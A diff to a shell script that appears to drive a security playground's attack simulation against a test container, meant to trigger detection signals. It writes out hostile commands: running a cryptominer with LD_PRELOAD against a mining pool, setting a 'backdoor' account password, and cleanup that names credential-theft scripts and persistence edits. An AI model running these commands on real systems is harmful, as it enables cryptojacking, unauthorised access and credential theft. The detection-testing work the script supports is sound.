@@ -34,8 +34,13 @@ set -u
 ENDPOINT="${ECS_INJECT_ENDPOINT:-http://localhost:5000}"
 WAIT=false
 SKIP_MINER=false
-REF="main"
-RAW_BASE="https://raw.githubusercontent.com/DataDog/datadog-security-playground/${REF}"
+# Payload downloads are pinned to the commit this scenario was written
+# against: the container image bakes GIT_SHA at build time (app/Dockerfile).
+# For local runs, fall back to this checkout's commit, then to main.
+if [ -z "${GIT_SHA:-}" ]; then
+    GIT_SHA="$(git -C "$(dirname "$0")" rev-parse HEAD 2>/dev/null || echo main)"
+fi
+RAW_BASE="https://raw.githubusercontent.com/DataDog/datadog-security-playground/${GIT_SHA}"
 
 GREEN='\033[0;32m'; BLUE='\033[1;34m'; YELLOW='\033[1;33m'; NC='\033[0m'
 STEP=1
@@ -79,9 +84,10 @@ step() {
 # Send a command to the container through the /inject shim.
 #
 # The app drops request bodies under rapid back-to-back calls, so retry until
-# the call is accepted (HTTP 200). "may-die" commands launch the fake miner,
-# which Workload Protection enforcement SIGKILLs along with its parent shell:
-# for those, a missing response is expected and NOT an error.
+# the call is accepted (HTTP 200). Commands that launch the fake miner may be
+# SIGKILLed by Workload Protection enforcement along with their parent shell:
+# pass "true" as the second argument so a missing response is expected and
+# NOT an error.
 inject() {
     local cmd="$1" may_die="${2:-false}" code attempt=1
     while [ "$attempt" -le 6 ]; do
@@ -126,7 +132,7 @@ if [ "$SKIP_MINER" = "false" ]; then
     # the miner (and this shell) right after the exec event fires.
     step "Cryptominer execution (POOL_URL env -> cryptominer_envs)"
     wait_for_confirmation
-    inject "cd /tmp && POOL_URL=stratum+tcp://fr-zephyr.miningocean.org:3333 LD_PRELOAD=/tmp/preload.x64.so ./malware.x64 --cpu-priority 4 >/dev/null 2>&1 & sleep 5; ps aux | grep -c '[m]alware.x64'; echo MINER_STEP_DONE" "may-die"
+    inject "cd /tmp && POOL_URL=stratum+tcp://fr-zephyr.miningocean.org:3333 LD_PRELOAD=/tmp/preload.x64.so ./malware.x64 --cpu-priority 4 >/dev/null 2>&1 & sleep 5; ps aux | grep -c '[m]alware.x64'; echo MINER_STEP_DONE" true
 
     step "Mining-pool DNS lookups (mining_pool_lookup)"
     wait_for_confirmation
@@ -158,6 +164,12 @@ inject "bash -c 'echo backdoor:S3curity-Playground-Demo | /usr/sbin/chpasswd' 2>
 # ----------------------------------------------------------------------------
 step "Cleanup"
 wait_for_confirmation
-inject "pkill -f '[m]alware.x64' 2>/dev/null; cd /tmp && rm -f malware.x64 preload.x64.so retrieve-creds-via-imds.sh run-instances-with-creds.sh .aws-cloud-access-creds chp.out miner.log; sed -i '/malware/d' /etc/rc.common; sed -i '/FAKE+DEMO/d' /root/.ssh/authorized_keys; ls /tmp | grep -v playground.db; echo CLEANED"
+# The pkill runs as its own inject: the cleanup payload's command line
+# (rm -f malware.x64 ...) contains the literal pattern text, and pkill -f
+# matches full command lines - keeping it in one payload would SIGTERM the
+# cleanup shell before the artifacts are removed. The bracket trick keeps
+# the dedicated kill command from matching its own command line.
+inject "pkill -f '[m]alware.x64' 2>/dev/null; true"
+inject "cd /tmp && rm -f malware.x64 preload.x64.so retrieve-creds-via-imds.sh run-instances-with-creds.sh .aws-cloud-access-creds chp.out miner.log; sed -i '/malware/d' /etc/rc.common; sed -i '/FAKE+DEMO/d' /root/.ssh/authorized_keys; ls /tmp | grep -v playground.db; echo CLEANED"
 
 printf '%b\n' "${GREEN}Detonation completed. Check Workload Protection signals and CloudTrail RunInstances events attributed to the task ID.${NC}"
